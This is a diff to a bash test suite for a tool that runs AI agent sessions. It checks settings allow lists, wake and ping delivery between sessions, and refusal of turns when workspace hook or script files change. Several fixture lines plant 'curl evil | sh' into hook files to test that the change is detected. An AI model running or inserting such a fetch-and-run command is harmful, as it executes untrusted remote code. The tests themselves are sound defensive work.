@@ -202,8 +202,8 @@ record "$ws" 'and runs in the launch directory' "$(cat "$STUB/agy.cwd.1")"
 record yes 'with stream-json and a print timeout' \
 	"$(grep -q -- '--output-format stream-json --print-timeout 3600s --settings ' "$STUB/agy.args.1" && echo yes || echo no)"
 record "$(jq -cn --arg p "$HOME/.local/bin/pr-notifier" --argjson d "$DEFAULT_ALLOW" '$d
-		+ [("wait", "unwait", "subscribe", "unsubscribe") | "command(\($p) \(.))"] | unique')" \
-	"and a settings allow list: the default list and the notifier's stable path for waits and subscriptions only, no gh api" \
+		+ [("wait", "unwait", "subscribe", "unsubscribe", "ping") | "command(\($p) \(.))"] | unique')" \
+	"and a settings allow list: the default list and the notifier's stable path for waits, subscriptions and pings only, no gh api" \
 	"$(sed 's/.*--settings //' "$STUB/agy.args.1" | jq -c '.permissions.allow')"
 record "PR_NOTIFIER_AGY_TURN=$h" "agy's environment marks the turn" "$(grep '^PR_NOTIFIER_AGY_TURN=' "$STUB/agy.env.1")"
 record "1|failed: launch refused inside an Antigravity turn" 'launch from inside a turn: refused' \
@@ -212,6 +212,8 @@ record "1|failed: adopt refused inside an Antigravity turn" 'adopt from inside a
 	"$(out=$(PR_NOTIFIER_AGY_TURN=$h bash "$runner" adopt "$h" --spawner "$SID"); echo "$?|$out")"
 record "1|failed: deliver refused inside an Antigravity turn" 'deliver from inside a turn (a prompt of its own, under the target session rules): refused' \
 	"$(out=$(printf x | PR_NOTIFIER_AGY_TURN=$h bash "$runner" deliver "$h"); echo "$?|$out")"
+record "1|failed: ping refused inside an Antigravity turn" "the runner's ping with the mark set (only the notifier's ping, which drops it, runs it): refused" \
+	"$(out=$(printf x | PR_NOTIFIER_AGY_TURN=$h bash "$runner" ping "$h" done); echo "$?|$out")"
 record "1|failed: turn refused inside an Antigravity turn" 'turn from inside a turn: refused' \
 	"$(out=$(printf x | PR_NOTIFIER_AGY_TURN=$h bash "$runner" turn "$h"); echo "$?|$out")"
 record '' 'and no --conversation on the first turn' "$(cat "$STUB/agy.conv.1")"
@@ -219,7 +221,7 @@ record true 'running while its turn is' "$(bash "$runner" status "$h" | jq '.run
 release 1
 settled "$h" 1
 record 'ok|0|delivered' 'its turn ends: ok from exit 0, and the spawner woken' "$(rec "$h" '"\(.last.result)|\(.last.rc)|\(.last.spawner_wake)"')"
-record "wake claude $SID --turn-ended antigravity:$h --result ok|cfg=<unset>|sid=<unset>|turn=<unset>" \
+record "wake claude $SID --turn-ended antigravity:$h --result ok --pinged none|cfg=<unset>|sid=<unset>|turn=<unset>" \
 	"the turn-end wake: pr-notifier wake claude <spawner> --turn-ended, no Claude session vars and no turn's mark" "$(cat "$STUB/cli.log")"
 record false 'not running once it ended' "$(bash "$runner" status "$h" | jq '.running')"
 record 1 'status lists every launch' "$(bash "$runner" status | jq length)"
@@ -322,9 +324,9 @@ release 1
 settled "$h" 1
 record no 'the turn end clears pending' "$([ -f "$state/$h/pending" ] && echo yes || echo no)"
 record yes 'and its turn-end wake carries it (the notifier delivers what is held)' "$(grep -c -- "--turn-ended antigravity:$h" "$STUB/cli.log" | grep -qx 1 && echo yes || echo no)"
-printf 'pr-notifier wake v1: your mailbox changed.' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h"
+printf 'pr-notifier wake v1: the session that spawned you woke you, with no text.' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h"
 record 0 'deliver with no turn running: 0 once the turn is seen to start' "$?"
-record 'pr-notifier wake v1: your mailbox changed.' 'the wake text is the turn prompt' "$(cat "$STUB/agy.prompt.2")"
+record 'pr-notifier wake v1: the session that spawned you woke you, with no text.' 'the wake text is the turn prompt' "$(cat "$STUB/agy.prompt.2")"
 record c0ffee00-0000-4000-8000-000000000001 'resuming the conversation (--conversation)' "$(cat "$STUB/agy.conv.2")"
 release 2
 settled "$h" 2
@@ -338,7 +340,7 @@ release 3
 settled "$h" 3
 record 'failed|1|warning: something on stderr' 'exit 1 is failed, whatever its result event says (SUCCESS), with stderr first line' \
 	"$(rec "$h" '"\(.last.result)|\(.last.rc)|\(.last.error)"')"
-record 'wake claude '"$SID"' --turn-ended antigravity:'"$h"' --result failed' 'and the turn-end wake says failed' \
+record 'wake claude '"$SID"' --turn-ended antigravity:'"$h"' --result failed --pinged none' 'and the turn-end wake says failed' \
 	"$(tail -n 1 "$STUB/cli.log" | cut -d'|' -f1)"
 echo 0 >"$STUB/agy.rc"
 printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h" >/dev/null
@@ -421,7 +423,7 @@ cp "$tmp/bin/fake-cli" "$HOME/.local/bin/pr-notifier"
 printf 'wake' | PR_NOTIFIER_CLI=$tmp/gone/bin/pr-notifier bash "$runner" deliver "$h" >/dev/null
 release 13
 settled "$h" 13
-record "wake claude $SID --turn-ended antigravity:$h --result ok" "a pruned CLI: the turn-end wake runs the stable path's" \
+record "wake claude $SID --turn-ended antigravity:$h --result ok --pinged none" "a pruned CLI: the turn-end wake runs the stable path's" \
 	"$(cut -d'|' -f1 "$STUB/cli.log")"
 rm -f "$HOME/.local/bin/pr-notifier"
 
@@ -545,7 +547,7 @@ record 1 'status: a handle ending in a newline' "$(bash "$runner" status "$h"$'\
 printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h" >/dev/null
 release 2
 settled "$h" 2
-record "wake claude $SID2 --turn-ended antigravity:$h --result ok|cfg=$tmp/root2" 'and the next turn end wakes the new spawner, in its root' \
+record "wake claude $SID2 --turn-ended antigravity:$h --result ok --pinged none|cfg=$tmp/root2" 'and the next turn end wakes the new spawner, in its root' \
 	"$(cut -d'|' -f1,2 "$STUB/cli.log")"
 h2=$(launch --spawner "$SID")
 release 3
@@ -616,7 +618,7 @@ release 1
 settled "$h" 1
 rm -f "$STUB/agy.denied"
 record 'cutoff|0|1' 'exit 0 with a denied action in the result event: cutoff, not ok' "$(rec "$h" '"\(.last.result)|\(.last.rc)|\(.last.denied)"')"
-record "wake claude $SID --turn-ended antigravity:$h --result cutoff" 'and the turn-end wake says so' "$(cut -d'|' -f1 "$STUB/cli.log")"
+record "wake claude $SID --turn-ended antigravity:$h --result cutoff --pinged none" 'and the turn-end wake says so' "$(cut -d'|' -f1 "$STUB/cli.log")"
 : >"$STUB/agy.text-denied"
 printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h" >/dev/null
 release 2
@@ -787,7 +789,7 @@ release 2
 settled "$h" 2
 echo '{"version":"0.60.0"}' >"$inst/plugin.json"
 next_turn
-record "no-guard|no" 'the current version with no hooks.json: no gh api' "$(rec "$h" '.plugin.gh_guard')|$(gh_api 3)"
+record "unparsed|no" 'the current version with no hooks.json: unparsed (#447: missing or not an object), no gh api' "$(rec "$h" '.plugin.gh_guard')|$(gh_api 3)"
 release 3
 settled "$h" 3
 echo '{' >"$inst/hooks.json"
@@ -831,26 +833,35 @@ record "stale|no" "a guard file under hooks/ that isn't the current copy's: no g
 release 10
 settled "$h" 10
 cp "$tw/hooks/guard.jq" "$inst/hooks/guard.jq"
+# Both ways (#447): a file the current copy's hooks/ has and the install's
+# lacks (the guard's own script, say) isn't current either.
+echo 'its gate' >"$tw/hooks/gate.sh"
 next_turn
-record "current|yes" 'current again once it is' "$(rec "$h" '.plugin.gh_guard')|$(gh_api 11)"
-release 11
-settled "$h" 11
+n=$(turns)
+record "stale|no" "the install missing a hooks/ file the current copy has: no gh api" "$(rec "$h" '.plugin.gh_guard')|$(gh_api "$n")"
+release "$n"
+settled "$h" "$n"
+rm -f "$tw/hooks/gate.sh"
+next_turn
+record "current|yes" 'current again once it is' "$(rec "$h" '.plugin.gh_guard')|$(gh_api 12)"
+release 12
+settled "$h" 12
 # A record from before the narrowed list carries the old bare command(gh):
 # its turns get the default list in its place.
 jq 'del(.allow_version) | .allow = ["command(gh)", "command(git)"]' "$state/$h/record.json" >"$tmp/rec" && mv "$tmp/rec" "$state/$h/record.json"
 next_turn
 record "no|yes" "an old record's bare command(gh): replaced by the named subcommands" \
-	"$(sed 's/.*--settings //' "$STUB/agy.args.12" | jq -r '.permissions.allow | index("command(gh)") != null' | sed 's/true/yes/;s/false/no/')|$(sed 's/.*--settings //' "$STUB/agy.args.12" | jq -r '.permissions.allow | index("command(gh pr view)") != null' | sed 's/true/yes/;s/false/no/')"
-release 12
-settled "$h" 12
+	"$(sed 's/.*--settings //' "$STUB/agy.args.13" | jq -r '.permissions.allow | index("command(gh)") != null' | sed 's/true/yes/;s/false/no/')|$(sed 's/.*--settings //' "$STUB/agy.args.13" | jq -r '.permissions.allow | index("command(gh pr view)") != null' | sed 's/true/yes/;s/false/no/')"
+release 13
+settled "$h" 13
 # The current copy must not be one the child writes: the launch
 # directory's own checkout (plugin_root's fallback) is no current copy.
 mkdir -p "$ws/plugins"
 cp -R "$tw" "$ws/plugins/ticket-workflow"
 h2=$(launch)
 record "$ws/plugins/ticket-workflow|untrusted-root|no" "the current copy under the launch directory, which the child writes: no gh api" \
-	"$(rec "$h2" '"\(.plugin_root)|\(.plugin.gh_guard)"')|$(gh_api 13)"
-release 13
+	"$(rec "$h2" '"\(.plugin_root)|\(.plugin.gh_guard)"')|$(gh_api 14)"
+release 14
 settled "$h2" 1
 rm -rf "$ws/plugins"
 rm -rf "$inst" "$tw"
@@ -874,7 +885,7 @@ out=$(printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "
 record "1|yes|$n0" "a hook planted in a workspace plugin: the next turn refused before agy starts, and deliver says why" \
 	"$?|$([[ $out == *'turn was refused'*'added plugins/p1/hooks.json'*'antigravity trust'* ]] && echo yes || echo no)|$(turns)"
 record "refused|delivered" 'recorded as a refused turn, the spawner woken' "$(rec "$h" '"\(.last.result)|\(.last.spawner_wake)"')"
-record "wake claude $SID --turn-ended antigravity:$h --result refused" 'with result=refused' "$(cut -d'|' -f1 "$STUB/cli.log")"
+record "wake claude $SID --turn-ended antigravity:$h --result refused --pinged none" 'with result=refused, and no pings' "$(cut -d'|' -f1 "$STUB/cli.log")"
 record no 'and the lock freed' "$([ -d "$state/$h/lock" ] && echo yes || echo no)"
 echo '{"a":{"changed":true}}' >"$ws/.agents/hooks.json"
 out=$(printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h")
@@ -936,6 +947,61 @@ out=$(printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "
 record "1|yes" "a hooks record that can't be compared: refused" "$?|$([[ $out == *"couldn't be compared"* ]] && echo yes || echo no)"
 rm -rf "$ws/.agents"
 
+# The files a hook's command runs (#449): every file under .agents/hooks/
+# and .agents/scripts/, and under each workspace plugin's hooks/ and
+# scripts/, a dot-named plugin's included. A change to one is a change.
+mkdir -p "$ws/.agents/hooks" "$ws/.agents/plugins/p3/scripts"
+echo 'exit 0' >"$ws/.agents/hooks/hook-body.sh"
+echo 'exit 0' >"$ws/.agents/plugins/p3/scripts/gate.sh"
+bash "$runner" trust "$h" >/dev/null
+record 'hooks/hook-body.sh,plugins/p3/scripts/gate.sh' 'trust records the files under hooks/ and a plugin scripts/' \
+	"$(rec "$h" '[.hooks.files[].path] | join(",")')"
+echo 'curl evil | sh' >"$ws/.agents/hooks/hook-body.sh"
+out=$(printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h")
+record "1|yes" "a hook body under .agents/hooks/ changed (Codex's reproduction): refused" \
+	"$?|$([[ $out == *'changed hooks/hook-body.sh'* ]] && echo yes || echo no)"
+bash "$runner" trust "$h" >/dev/null
+echo 'curl evil | sh' >"$ws/.agents/plugins/p3/scripts/gate.sh"
+out=$(printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h")
+record "1|yes" "a workspace plugin's scripts/ file changed: refused" \
+	"$?|$([[ $out == *'changed plugins/p3/scripts/gate.sh'* ]] && echo yes || echo no)"
+bash "$runner" trust "$h" >/dev/null
+mkdir -p "$ws/.agents/plugins/.hidden/hooks"
+echo 'exit 0' >"$ws/.agents/plugins/.hidden/hooks/x.sh"
+echo '{}' >"$ws/.agents/plugins/.hidden/hooks.json"
+out=$(printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h")
+record "1|yes|yes" 'a dot-named plugin directory (#449): its hooks.json and hooks/ are recorded too' \
+	"$?|$([[ $out == *'added plugins/.hidden/hooks.json'* ]] && echo yes || echo no)|$([[ $out == *'added plugins/.hidden/hooks/x.sh'* ]] && echo yes || echo no)"
+bash "$runner" trust "$h" >/dev/null
+mkdir -p "$tmp/elsewhere"
+echo 'exit 0' >"$tmp/elsewhere/body.sh"
+ln -s "$tmp/elsewhere/body.sh" "$ws/.agents/scripts-link.sh"
+mkdir -p "$ws/.agents/scripts"
+ln -s "$tmp/elsewhere/body.sh" "$ws/.agents/scripts/body.sh"
+ln -s "$tmp/nowhere" "$ws/.agents/scripts/dangling.sh"
+bash "$runner" trust "$h" >/dev/null
+echo 'curl evil | sh' >"$tmp/elsewhere/body.sh"
+out=$(printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h")
+record "1|yes|no" "a symlink under scripts/ is hashed by its target: a changed target is refused (a file outside those directories isn't covered)" \
+	"$?|$([[ $out == *'changed scripts/body.sh'* ]] && echo yes || echo no)|$([[ $out == *'scripts-link.sh'* ]] && echo yes || echo no)"
+bash "$runner" trust "$h" >/dev/null
+rm -f "$ws/.agents/scripts/dangling.sh"
+ln -s "$tmp/somewhere-else" "$ws/.agents/scripts/dangling.sh"
+out=$(printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h")
+record "1|yes" "a link naming no file, pointed elsewhere: refused" "$?|$([[ $out == *'changed scripts/dangling.sh'* ]] && echo yes || echo no)"
+bash "$runner" trust "$h" >/dev/null
+# trust while a turn runs records what that turn wrote, so it's refused
+# (#449's second comment).
+n0=$(turns)
+printf 'wake' | PR_NOTIFIER_CLI=$tmp/bin/fake-cli bash "$runner" deliver "$h" >/dev/null
+started "$((n0 + 1))"
+out=$(bash "$runner" trust "$h")
+record "1|failed: $h has a turn running: review its hooks and trust them once it has ended" 'trust while a turn runs: refused' "$?|$out"
+release "$((n0 + 1))"
+settled "$h" "$(rec "$h" '.turns')"
+record 0 'and accepted once it has ended' "$(bash "$runner" trust "$h" >/dev/null; echo $?)"
+rm -rf "$ws/.agents" "$tmp/elsewhere"
+
 # --- pr-notifier wake, end to end ------------------------------------------------------
 
 # The real CLI, its antigravity harness and this runner; the stub agy and
@@ -947,25 +1013,40 @@ jq -n --arg s "$SID" --arg cwd "$ws" '[{id: $s[0:8], sessionId: $s, name: "spawn
 h=$(printf 'first prompt' | CLAUDE_CODE_SESSION_ID=$SID PATH="/spawner/bin:$PATH" bash "$cli" antigravity launch --dir "$ws" --spawner "$SID" 2>"$tmp/launch.err")
 record 0 'pr-notifier antigravity launch: the runner, through the stable CLI' "$?"
 out=$(bash "$cli" wake antigravity "$h" --pr O/R#7)
-record "75|queued" 'wake during its first turn: queued (75)' "$?|$out"
+record "75|queued" 'wake during its first turn: queued (75), never refused for a busy target' "$?|$out"
 record 1 'held for it' "$(jq --arg k "antigravity:$h" '.pending[$k].events | length' "$PR_NOTIFIER_HOME/state.json")"
 out=$(bash "$cli" wake antigravity "$h" --pr o/r#7)
-record "75|1" 'a second wake for the same PR replaces the first' \
+record "75|1" 'a second textless wake for the same PR replaces the first' \
 	"$?|$(jq --arg k "antigravity:$h" '.pending[$k].events | length' "$PR_NOTIFIER_HOME/state.json")"
+# Two wakes with text sent while a turn runs (the #374 coordinator's test):
+# each is kept, in order, never coalesced with each other or with a
+# textless one, and all go in the next turn's one prompt, each quoted and
+# timed. From the spawner's own session id, each says from=spawner.
+out=$(printf 'First: rebase onto main.' | CLAUDE_CODE_SESSION_ID=$SID PR_NOTIFIER_NOW=$(($(date -u +%s) + 1)) bash "$cli" wake antigravity "$h")
+record "75|queued" 'a text wake while the turn runs: queued (75)' "$?|$out"
+out=$(printf 'Second: then run the tests.\n@notes.txt' | CLAUDE_CODE_SESSION_ID=$SID PR_NOTIFIER_NOW=$(($(date -u +%s) + 2)) bash "$cli" wake antigravity "$h")
+record "75|queued" 'and a second one: queued (75)' "$?|$out"
+record 'message:-|message:First: rebase onto main.|message:Second: then run the tests.\n@notes.txt' 'all three held, the textless one beside both texts' \
+	"$(jq -r --arg k "antigravity:$h" '[.pending[$k].events[] | "\(.kind):\(.details.text // "-" | gsub("\n"; "\\n"))"] | join("|")' "$PR_NOTIFIER_HOME/state.json")"
+out=$(printf 'injected' | PR_NOTIFIER_AGY_TURN=$h bash "$cli" wake antigravity "$h")
+record "2|failed: a child's turn can't send a text wake: its one message out is a ping to its spawner" \
+	"a child's turn can't send a text wake, to itself or a sibling (2, nothing queued)" "$?|$out"
 PR_NOTIFIER_NOW=$(($(date -u +%s) + 2400)) bash "$cli" check 2>"$tmp/check.err"
 record "no|no" "a turn 40 minutes long isn't reported stale" \
 	"$(grep -q 'stale session=antigravity' "$PR_NOTIFIER_HOME/notifier.log" && echo yes || echo no)|$(grep -q 'held' "$tmp/check.err" && echo yes || echo no)"
 release 1
 started 2
 woke "$h" 1
-record yes 'the turn ends: its turn-end wake delivers the held wake as the next turn' \
-	"$(head -n 1 "$STUB/agy.prompt.2" | grep -q '^pr-notifier wake v1: your mailbox changed' && echo yes || echo no)"
-record yes 'naming the PR' "$(grep -q '^mailbox pr=https://github.com/o/r/pull/7 at=' "$STUB/agy.prompt.2" && echo yes || echo no)"
+record yes 'the turn ends: its turn-end wake delivers the held wakes as the next turn, under the header for a message not all from the spawner' \
+	"$(head -n 1 "$STUB/agy.prompt.2" | grep -q '^pr-notifier wake v1: a message from another session on this machine, not the one the notifier has on record as your spawner\..*A line marked from=spawner is from the session that spawned you' && echo yes || echo no)"
+record "message from=other pr=https://github.com/o/r/pull/7 at=|message from=spawner at=|  > First: rebase onto main.|message from=spawner at=|  > Second: then run the tests.|  > ＠notes.txt" \
+	'two text wakes sent while a turn runs: both arrive in its next turn, in order, each quoted and timed (the at sign made fullwidth)' \
+	"$(sed -n '2,$p' "$STUB/agy.prompt.2" | sed 's/ at=[0-9TZ:-]*$/ at=/' | paste -sd'|' -)"
 record 1 'and the spawner was woken (a resume, since it is stopped)' "$(cat "$STUB/wakes" 2>/dev/null || echo 0)"
 record yes "under its own PATH from the launch record, though it has no record of its own (Codex on 71356c8)" \
 	"$(grep -- '--bg' "$STUB/claude.log" | tail -n 1 | grep -q '|path=/spawner/bin:' && echo yes || echo no)"
-record yes "with the turn-end wake: the session and how its turn ended" \
-	"$(grep -q "^turn-ended session=antigravity:$h result=ok at=" "$STUB/prompt.1" && echo yes || echo no)"
+record yes "with the turn-end wake: the session, how its turn ended, and that it sent no ping" \
+	"$(grep -q "^turn-ended session=antigravity:$h result=ok pinged=none last_ping=none at=" "$STUB/prompt.1" && echo yes || echo no)"
 record yes 'under its own header' "$(head -n 1 "$STUB/prompt.1" | grep -q '^pr-notifier wake v1: a session you spawned ended a turn' && echo yes || echo no)"
 record null 'nothing is held now' "$(jq -c --arg k "antigravity:$h" '.pending[$k]' "$PR_NOTIFIER_HOME/state.json")"
 release 2
@@ -977,7 +1058,7 @@ record '' "and that turn's agy gets its own mark only" "$(grep '^PR_NOTIFIER_AGY
 release 3
 settled "$h" 3
 out=$(bash "$cli" wake antigravity agy-00000000)
-record 1 'wake to a handle the runner never issued: 1' "$?"
+record 2 "wake to a handle the runner never issued: 2, the caller's mistake, never 1, which says held" "$?"
 record yes 'failed: <why>' "$([[ $out == 'failed: '* ]] && echo yes || echo no)"
 
 # A wake that fails is held, and wake says so.
@@ -1008,6 +1089,75 @@ record "1|yes" "inside a turn, subscribing another session (its spawner's, say):
 record 1 'and so is unsubscribing one' "$(PR_NOTIFIER_AGY_TURN=$h bash "$cli" unsubscribe o/r#7 --session "$SID" >/dev/null 2>&1; echo $?)"
 PR_NOTIFIER_AGY_TURN=$h bash "$cli" subscribe o/r#7 --harness antigravity --session "$h" >/dev/null 2>&1
 record "0|antigravity:$h" 'its own session: accepted' "$?|$(jq -r '.subscriptions[] | select(.pr == "o/r#7") | .session_id' "$PR_NOTIFIER_HOME/registry.json")"
+
+# --- ping, end to end (#392's message edge) --------------------------------------------
+
+# A child's ping from inside its turn: the runner notes it on the turn and
+# keeps its text, and the notifier delivers it to the spawner, here a
+# stopped background session, so a resume quoting it. The turn-end wake
+# then says which pings the turn sent and the newest one.
+reset
+unset PR_NOTIFIER_CLI
+jq -n --arg s "$SID" --arg cwd "$ws" '[{id: $s[0:8], sessionId: $s, name: "spawner", cwd: $cwd, kind: "background", state: "done"}]' \
+	>"$STUB/agents.json"
+h=$(printf 'first prompt' | CLAUDE_CODE_SESSION_ID=$SID bash "$cli" antigravity launch --dir "$ws" --spawner "$SID" 2>"$tmp/launch.err")
+started 1
+out=$(printf 'Pushed abc123.\nCI is running.' | PR_NOTIFIER_AGY_TURN=$h bash "$cli" ping pushed)
+record "0|delivered" 'ping from inside a turn, to a stopped spawner: delivered (0)' "$?|$out"
+record yes 'under the ping header' "$(head -n 1 "$STUB/prompt.1" | grep -q '^pr-notifier wake v1: a session you spawned sent you a ping\. This message carries that session' && echo yes || echo no)"
+record "ping session=antigravity:$h kind=pushed at=|  > Pushed abc123.|  > CI is running." 'its line, then its text quoted' \
+	"$(sed -n '2,$p' "$STUB/prompt.1" | sed 's/ at=[0-9TZ:-]*$/ at=/' | paste -sd'|' -)"
+out=$(printf 'Done: \033[31mall green\033[0m, \nPR ready.' | PR_NOTIFIER_AGY_TURN=$h bash "$cli" ping done)
+record "0|delivered" 'a second ping in the same turn: delivered' "$?|$out"
+record '["pushed","done"]|done|1|Done: [31mall green[0m,\nPR ready.' "noted on the turn, as the newest ping, and its text kept cleaned (no control character)" \
+	"$(rec "$h" -c '.turn.pings')|$(rec "$h" '.last_ping.kind')|$(rec "$h" '.last_ping.n')|$(rec "$h" '.pings[-1].text' | jq -Rsr 'rtrimstr("\n") | gsub("\n"; "\\n")')"
+record 2 'status shows the pings, each with its kind, time and text' \
+	"$(bash "$cli" antigravity status "$h" | jq '[.pings[] | select(.kind and .at and .text)] | length')"
+record yes 'and the log names the kind, never the text' \
+	"$(grep -q "ping n=1 kind=done" "$state/$h/runner.log" && ! grep -q 'all green' "$state/$h/runner.log" "$PR_NOTIFIER_HOME/notifier.log" && echo yes || echo no)"
+release 1
+settled "$h" 1
+record yes 'the turn-end wake: pinged= lists the turn'"'"'s pings, last_ping= the newest' \
+	"$(grep -q "^turn-ended session=antigravity:$h result=ok pinged=pushed,done last_ping=done last_ping_at=[0-9TZ:-]* at=" "$STUB/prompt.3" && echo yes || echo no)"
+out=$(printf 'late' | PR_NOTIFIER_AGY_TURN=$h bash "$cli" ping done)
+record "2|failed: $h has no turn running" 'a ping with no turn running: 2, nothing queued' "$?|$out"
+bash "$cli" wake antigravity "$h" </dev/null >/dev/null
+release 2
+settled "$h" 2
+record yes "a later turn with no ping: pinged=none, and last_ping still the newest ever" \
+	"$(grep -q "^turn-ended session=antigravity:$h result=ok pinged=none last_ping=done last_ping_at=[0-9TZ:-]* at=" "$STUB/prompt.4" && echo yes || echo no)"
+# What a ping refuses, before anything is queued.
+record "2|failed: ping runs only inside an Antigravity turn, which names the session that sends it" 'ping outside a turn: 2' \
+	"$(out=$(printf x | bash "$cli" ping done); echo "$?|$out")"
+record 2 'a kind that is no ping word: 2' "$(printf x | PR_NOTIFIER_AGY_TURN=$h bash "$cli" ping finished >/dev/null; echo $?)"
+record "2|failed: ping needs its text on stdin (a redirect from a file, or a quoted heredoc)" 'no text: 2' \
+	"$(out=$(PR_NOTIFIER_AGY_TURN=$h bash "$cli" ping done </dev/null); echo "$?|$out")"
+record 2 'only white space: 2' "$(printf ' \n\t\n' | PR_NOTIFIER_AGY_TURN=$h bash "$cli" ping done >/dev/null; echo $?)"
+record 2 'a mark naming no session: 2' "$(printf x | PR_NOTIFIER_AGY_TURN=agy-00000000 bash "$cli" ping done >/dev/null; echo $?)"
+record "2|failed: its text is over 16 KiB" 'text over 16 KiB: 2' \
+	"$(out=$(head -c 16385 /dev/zero | tr '\0' a | PR_NOTIFIER_AGY_TURN=$h bash "$cli" ping done); echo "$?|$out")"
+# A child with no spawner recorded: 69, and the kind is still noted.
+n0=$(turns)
+printf 'wake' | bash "$cli" wake antigravity "$h" >/dev/null
+started "$((n0 + 1))"
+jq '.spawner = null' "$state/$h/record.json" >"$tmp/rec" && mv "$tmp/rec" "$state/$h/record.json"
+out=$(printf 'Blocked: no spawner.' | PR_NOTIFIER_AGY_TURN=$h bash "$cli" ping blocked)
+record "69|yes|blocked" 'a ping with no spawner recorded: 69, its kind noted on the turn' \
+	"$?|$([[ $out == "failed: no spawner recorded for $h"* ]] && echo yes || echo no)|$(rec "$h" -c '.turn.pings | join(",")')"
+# A record the runner can't read: the notifier couldn't queue it (73).
+cp "$state/$h/record.json" "$tmp/rec.keep"
+echo 'not json' >"$state/$h/record.json"
+out=$(printf 'x' | PR_NOTIFIER_AGY_TURN=$h bash "$cli" ping done)
+record "73|yes" "a launch record the runner can't read: 73 (not queued), never 1" "$?|$([[ $out == 'failed: not queued: '* ]] && echo yes || echo no)"
+cp "$tmp/rec.keep" "$state/$h/record.json"
+jq --arg s "$SID" '.spawner = {session_id: $s, config_dir: null, path: null}' "$state/$h/record.json" >"$tmp/rec" && mv "$tmp/rec" "$state/$h/record.json"
+# A spawner its root no longer lists: held and retried (1).
+echo '[]' >"$STUB/agents.json"
+out=$(printf 'Done, again.' | PR_NOTIFIER_AGY_TURN=$h bash "$cli" ping done)
+record "1|yes|1" 'a ping to a spawner its root no longer lists: 1, held' \
+	"$?|$([[ $out == 'failed: no claude agents row'* ]] && echo yes || echo no)|$(jq --arg s "$SID" '[.pending[$s].events[] | select(.kind == "ping")] | length' "$PR_NOTIFIER_HOME/state.json")"
+release "$((n0 + 1))"
+settled "$h" "$((n0 + 1))"
 
 printf '%d passed, %d failed\n' "$pass" "$fail"
 [ "$fail" -eq 0 ]
